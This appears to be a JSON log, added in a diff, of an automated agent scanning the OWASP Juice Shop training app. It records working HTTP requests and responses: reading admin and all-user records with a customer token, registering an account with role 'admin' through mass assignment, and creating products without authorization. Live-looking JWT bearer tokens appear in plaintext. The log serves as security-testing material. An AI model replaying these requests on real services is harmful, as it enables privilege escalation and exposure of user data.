+            "Authorization": "Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNiwidXNlcm5hbWUiOiIiLCJlbWFpbCI6InNjYW50ZXN0QGp1aWNlLmxvY2FsIiwicGFzc3dvcmQiOiIwY2ZmN2UxN2JjN2ZhZDFjODgxYWZjY2VlNjI4N2U4MCIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NiwiaWF0IjoxNzk3OTI0MTE2fQ.N9i9Rh_wiBPJ0FEfPn4ImqmmMZuyViFK7Mtbkaedzkr6grGcIwn5YnRP9MHi7EdTkPB8PrML2Z0woCP9kmBWLRj_f6ZfCN_4gvp_5SlZw4S2NJaXdQztbQEySIPJDILincDih_2GLBr7KT9roVsSjl6cgxw61rnrv9I6Hefpui4"
+          },
+          "method": "GET",
+          "path": "/api/Users/1"
+        },
+        "output": "<artifact name=\"response R53\">\n{\"request_id\": \"R53\", \"status\": 200, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"application/json; charset=utf-8\"}, \"body\": \"{\\\"status\\\":\\\"success\\\",\\\"data\\\":{\\\"id\\\":1,\\\"username\\\":\\\"\\\",\\\"email\\\":\\\"admin@juice-sh.op\\\",\\\"role\\\":\\\"admin\\\",\\\"deluxeToken\\\":\\\"\\\",\\\"lastLoginIp\\\":\\\"\\\",\\\"profileImage\\\":\\\"assets/public/images/uploads/defaultAdmin.png\\\",\\\"isActive\\\":true,\\\"createdAt\\\":\\\"2026-12-22T07:18:03.072Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:18:03.072Z\\\",\\\"deletedAt\\\":null}}\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 7761,
+        "tokens_out": 1319
+      },
+      {
+        "step": 25,
+        "tool": "http_request",
+        "input": {
+          "headers": {
+            "Authorization": "Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNiwidXNlcm5hbWUiOiIiLCJlbWFpbCI6InNjYW50ZXN0QGp1aWNlLmxvY2FsIiwicGFzc3dvcmQiOiIwY2ZmN2UxN2JjN2ZhZDFjODgxYWZjY2VlNjI4N2U4MCIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NiwiaWF0IjoxNzk3OTI0MTE2fQ.N9i9Rh_wiBPJ0FEfPn4ImqmmMZuyViFK7Mtbkaedzkr6grGcIwn5YnRP9MHi7EdTkPB8PrML2Z0woCP9kmBWLRj_f6ZfCN_4gvp_5SlZw4S2NJaXdQztbQEySIPJDILincDih_2GLBr7KT9roVsSjl6cgxw61rnrv9I6Hefpui4"
+          },
+          "method": "GET",
+          "path": "/rest/user/authentication-details"
+        },
+        "output": "<artifact name=\"response R54\">\n{\"request_id\": \"R54\", \"status\": 200, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"application/json; charset=utf-8\"}, \"body\": \"{\\\"status\\\":\\\"success\\\",\\\"data\\\":[{\\\"id\\\":1,\\\"username\\\":\\\"\\\",\\\"email\\\":\\\"admin@juice-sh.op\\\",\\\"password\\\":\\\"***\\\",\\\"role\\\":\\\"admin\\\",\\\"deluxeToken\\\":\\\"\\\",\\\"lastLoginIp\\\":\\\"\\\",\\\"profileImage\\\":\\\"assets/public/images/uploads/defaultAdmin.png\\\",\\\"totpSecret\\\":\\\"\\\",\\\"isActive\\\":true,\\\"createdAt\\\":\\\"2026-12-22T07:18:03.072Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:18:03.072Z\\\",\\\"deletedAt\\\":null,\\\"lastLoginTime\\\":1797923973},{\\\"id\\\":2,\\\"username\\\":\\\"\\\",\\\"email\\\":\\\"jim@juice-sh.op\\\",\\\"password\\\":\\\"***\\\",\\\"role\\\":\\\"customer\\\",\\\"deluxeToken\\\":\\\"\\\",\\\"lastLoginIp\\\":\\\"\\\",\\\"profileImage\\\":\\\"assets/public/images/uploads/default.svg\\\",\\\"totpSecret\\\":\\\"\\\",\\\"isActive\\\":true,\\\"createdAt\\\":\\\"2026-12-22T07:18:03.073Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:18:03.073Z\\\",\\\"deletedAt\\\":null,\\\"lastLoginTime\\\":null},{\\\"id\\\":3,\\\"username\\\":\\\"\\\",\\\"email\\\":\\\"bender@juice-sh.op\\\",\\\"password\\\":\\\"***\\\",\\\"role\\\":\\\"customer\\\",\\\"deluxeToken\\\":\\\"\\\",\\\"lastLoginIp\\\":\\\"\\\",\\\"profileImage\\\":\\\"assets/public/images/uploads/default.svg\\\",\\\"totpSecret\\\":\\\"\\\",\\\"isActive\\\":true,\\\"createdAt\\\":\\\"2026\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 7761,
+        "tokens_out": 1319
+      },
+      {
+        "step": 26,
+        "tool": "http_request",
+        "input": {
+          "body": {
+            "email": "adminreg1@juice.local",
+            "password": "Passw0rd!Scan2",
+            "passwordRepeat": "Passw0rd!Scan2",
+            "role": "admin",
+            "securityAnswer": "x",
+            "securityQuestion": {
+              "id": 1,
+              "question": "Your eldest siblings middle name?"
+            }
+          },
+          "method": "POST",
+          "path": "/api/Users"
+        },
+        "output": "<artifact name=\"response R55\">\n{\"request_id\": \"R55\", \"status\": 201, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Location\": \"/api/Users/27\", \"Content-Type\": \"application/json; charset=utf-8\"}, \"body\": \"{\\\"status\\\":\\\"success\\\",\\\"data\\\":{\\\"username\\\":\\\"\\\",\\\"deluxeToken\\\":\\\"\\\",\\\"lastLoginIp\\\":\\\"0.0.0.0\\\",\\\"profileImage\\\":\\\"/assets/public/images/uploads/defaultAdmin.png\\\",\\\"isActive\\\":true,\\\"id\\\":27,\\\"email\\\":\\\"adminreg1@juice.local\\\",\\\"role\\\":\\\"admin\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:23:25.446Z\\\",\\\"createdAt\\\":\\\"2026-12-22T07:23:25.446Z\\\",\\\"deletedAt\\\":null}}\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 7126,
+        "tokens_out": 519
+      },
+      {
+        "step": 27,
+        "tool": "run_oracle",
+        "input": {
+          "body": {
+            "email": "ora_probe1@juice.local",
+            "password": "Passw0rd!Scan3",
+            "passwordRepeat": "Passw0rd!Scan3",
+            "securityAnswer": "x",
+            "securityQuestion": {
+              "id": 1,
+              "question": "Your eldest siblings middle name?"
+            }
+          },
+          "control_value": "customer",
+          "field": "role",
+          "identity": "none",
+          "kind": "mass_assignment",
+          "marker": "\"role\":\"admin\"",
+          "method": "POST",
+          "path": "/api/Users",
+          "value": "admin"
+        },
+        "output": "<artifact name=\"oracle mass_assignment\">\n{\"verdict\": \"not_confirmed\", \"kind\": \"mass_assignment\", \"detail\": \"'\\\"role\\\":\\\"admin\\\"' does not appear after the privileged write: the field was likely stripped or ignored\", \"request_ids\": [\"R56\", \"R57\", \"R58\", \"R59\", \"R60\", \"R61\"], \"artifact\": {}, \"note\": \"not confirmed means this check did not show it, not that it is safe\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 4898,
+        "tokens_out": 756
+      },
+      {
+        "step": 28,
+        "tool": "http_request",
+        "input": {
+          "body": {
+            "email": "adminreg1@juice.local",
+            "password": "Passw0rd!Scan2"
+          },
+          "method": "POST",
+          "path": "/rest/user/login"
+        },
+        "output": "<artifact name=\"response R62\">\n{\"request_id\": \"R62\", \"status\": 200, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"application/json; charset=utf-8\"}, \"body\": \"{\\\"authentication\\\":{\\\"token\\\":\\\"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNywidXNlcm5hbWUiOiIiLCJlbWFpbCI6ImFkbWlucmVnMUBqdWljZS5sb2NhbCIsInBhc3N3b3JkIjoiOTc5MTNhZjgwOGZhYjAwOTY2MzI0MmE3M2ZjNGM0OGEiLCJyb2xlIjoiYWRtaW4iLCJkZWx1eGVUb2tlbiI6IiIsImxhc3RMb2dpbklwIjoiMC4wLjAuMCIsInByb2ZpbGVJbWFnZSI6Ii9hc3NldHMvcHVibGljL2ltYWdlcy91cGxvYWRzL2RlZmF1bHRBZG1pbi5wbmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MjM6MjUuNDQ2ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MjM6MjUuNDQ2ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NywiaWF0IjoxNzk3OTI0MjE5fQ.IEeB96HrXdMtEskoDNBYraazSBWLXyvg_Pe30fdeP0R1RJam8LayMN_GrSDD0QXmSrB9mQaRhCPtK2tuWkYzkZasfVhjxDzrOflwdaNPR4DgQ-dZwfFmdrpDVngYqgykS3DfsSNa6HsKzQoxT-ShJkcrvK5-wlUyZpUUCLcg4us\\\",\\\"bid\\\":7,\\\"umail\\\":\\\"adminreg1@juice.local\\\"}}\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 427,
+        "tokens_out": 558
+      },
+      {
+        "step": 29,
+        "tool": "http_request",
+        "input": {
+          "method": "GET",
+          "path": "/rest/user/authentication-details"
+        },
+        "output": "<artifact name=\"response R63\">\n{\"request_id\": \"R63\", \"status\": 401, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"text/html; charset=utf-8\"}, \"body\": \"<html>\\n  <head>\\n    <meta charset='utf-8'> \\n    <title>UnauthorizedError: No Authorization header was found</title>\\n    <style>* {\\n  margin: 0;\\n  padding: 0;\\n  outline: 0;\\n}\\n\\nbody {\\n  padding: 80px 100px;\\n  font: 13px \\\"Helvetica Neue\\\", \\\"Lucida Grande\\\", \\\"Arial\\\";\\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));\\n  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);\\n  background-repeat: no-repeat;\\n  color: #555;\\n  -webkit-font-smoothing: antialiased;\\n}\\nh1, h2 {\\n  font-size: 22px;\\n  color: #343434;\\n}\\nh1 em, h2 em {\\n  padding: 0 5px;\\n  font-weight: normal;\\n}\\nh1 {\\n  font-size: 60px;\\n}\\nh2 {\\n  margin-top: 10px;\\n}\\nul li {\\n  list-style: none;\\n}\\n#stacktrace {\\n  margin-left: 60px;\\n}\\n</style>\\n  </head>\\n  <body>\\n    <div id=\\\"wrapper\\\">\\n      <h1>OWASP Juice Shop (Express ^4.22.1)</h1>\\n      <h2><em>401</em> UnauthorizedError: No Authorization header was found</h2>\\n      <ul id=\\\"stacktrace\\\"></ul>\\n    </div>\\n  </body>\\n</html>\\n\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 3565,
+        "tokens_out": 1937
+      },
+      {
+        "step": 29,
+        "tool": "http_request",
+        "input": {
+          "body": {
+            "description": "proof",
+            "image": "apple.png",
+            "name": "Scan Proof Juice",
+            "price": 1.5
+          },
+          "headers": {
+            "Authorization": "Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNiwidXNlcm5hbWUiOiIiLCJlbWFpbCI6InNjYW50ZXN0QGp1aWNlLmxvY2FsIiwicGFzc3dvcmQiOiIwY2ZmN2UxN2JjN2ZhZDFjODgxYWZjY2VlNjI4N2U4MCIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NiwiaWF0IjoxNzk3OTI0MTE2fQ.N9i9Rh_wiBPJ0FEfPn4ImqmmMZuyViFK7Mtbkaedzkr6grGcIwn5YnRP9MHi7EdTkPB8PrML2Z0woCP9kmBWLRj_f6ZfCN_4gvp_5SlZw4S2NJaXdQztbQEySIPJDILincDih_2GLBr7KT9roVsSjl6cgxw61rnrv9I6Hefpui4"
+          },
+          "method": "POST",
+          "path": "/api/Products"
+        },
+        "output": "<artifact name=\"response R64\">\n{\"request_id\": \"R64\", \"status\": 201, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Location\": \"/api/Products/57\", \"Content-Type\": \"application/json; charset=utf-8\"}, \"body\": \"{\\\"status\\\":\\\"success\\\",\\\"data\\\":{\\\"id\\\":57,\\\"description\\\":\\\"proof\\\",\\\"image\\\":\\\"apple.png\\\",\\\"name\\\":\\\"Scan Proof Juice\\\",\\\"price\\\":1.5,\\\"updatedAt\\\":\\\"2026-12-22T07:23:54.103Z\\\",\\\"createdAt\\\":\\\"2026-12-22T07:23:54.103Z\\\",\\\"deluxePrice\\\":null,\\\"alternateImages\\\":null,\\\"deletedAt\\\":null}}\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 3565,
+        "tokens_out": 1937
+      },
+      {
+        "step": 30,
+        "tool": "http_request",
+        "input": {
+          "method": "GET",
+          "path": "/api/Products/57"
+        },
+        "output": "<artifact name=\"response R65\">\n{\"request_id\": \"R65\", \"status\": 200, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"application/json; charset=utf-8\"}, \"body\": \"{\\\"status\\\":\\\"success\\\",\\\"data\\\":{\\\"id\\\":57,\\\"name\\\":\\\"Scan Proof Juice\\\",\\\"description\\\":\\\"proof\\\",\\\"price\\\":1.5,\\\"deluxePrice\\\":null,\\\"image\\\":\\\"apple.png\\\",\\\"alternateImages\\\":null,\\\"createdAt\\\":\\\"2026-12-22T07:23:54.103Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:23:54.103Z\\\",\\\"deletedAt\\\":null}}\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 4559,
+        "tokens_out": 1865
+      },
+      {
+        "step": 30,
+        "tool": "http_request",
+        "input": {
+          "headers": {
+            "Authorization": "Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNiwidXNlcm5hbWUiOiIiLCJlbWFpbCI6InNjYW50ZXN0QGp1aWNlLmxvY2FsIiwicGFzc3dvcmQiOiIwY2ZmN2UxN2JjN2ZhZDFjODgxYWZjY2VlNjI4N2U4MCIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NiwiaWF0IjoxNzk3OTI0MTE2fQ.N9i9Rh_wiBPJ0FEfPn4ImqmmMZuyViFK7Mtbkaedzkr6grGcIwn5YnRP9MHi7EdTkPB8PrML2Z0woCP9kmBWLRj_f6ZfCN_4gvp_5SlZw4S2NJaXdQztbQEySIPJDILincDih_2GLBr7KT9roVsSjl6cgxw61rnrv9I6Hefpui4"
+          },
+          "method": "GET",
+          "path": "/rest/user/authentication-details"
+        },
+        "output": "<artifact name=\"response R66\">\n{\"request_id\": \"R66\", \"status\": 200, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"application/json; charset=utf-8\"}, \"body\": \"{\\\"status\\\":\\\"success\\\",\\\"data\\\":[{\\\"id\\\":1,\\\"username\\\":\\\"\\\",\\\"email\\\":\\\"admin@juice-sh.op\\\",\\\"password\\\":\\\"***\\\",\\\"role\\\":\\\"admin\\\",\\\"deluxeToken\\\":\\\"\\\",\\\"lastLoginIp\\\":\\\"\\\",\\\"profileImage\\\":\\\"assets/public/images/uploads/defaultAdmin.png\\\",\\\"totpSecret\\\":\\\"\\\",\\\"isActive\\\":true,\\\"createdAt\\\":\\\"2026-12-22T07:18:03.072Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:18:03.072Z\\\",\\\"deletedAt\\\":null,\\\"lastLoginTime\\\":1797923973},{\\\"id\\\":2,\\\"username\\\":\\\"\\\",\\\"email\\\":\\\"jim@juice-sh.op\\\",\\\"password\\\":\\\"***\\\",\\\"role\\\":\\\"customer\\\",\\\"deluxeToken\\\":\\\"\\\",\\\"lastLoginIp\\\":\\\"\\\",\\\"profileImage\\\":\\\"assets/public/images/uploads/default.svg\\\",\\\"totpSecret\\\":\\\"\\\",\\\"isActive\\\":true,\\\"createdAt\\\":\\\"2026-12-22T07:18:03.073Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:18:03.073Z\\\",\\\"deletedAt\\\":null,\\\"lastLoginTime\\\":null},{\\\"id\\\":3,\\\"username\\\":\\\"\\\",\\\"email\\\":\\\"bender@juice-sh.op\\\",\\\"password\\\":\\\"***\\\",\\\"role\\\":\\\"customer\\\",\\\"deluxeToken\\\":\\\"\\\",\\\"lastLoginIp\\\":\\\"\\\",\\\"profileImage\\\":\\\"assets/public/images/uploads/default.svg\\\",\\\"totpSecret\\\":\\\"\\\",\\\"isActive\\\":true,\\\"createdAt\\\":\\\"2026\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 4559,
+        "tokens_out": 1865
+      }
+    ]
+  }
+]
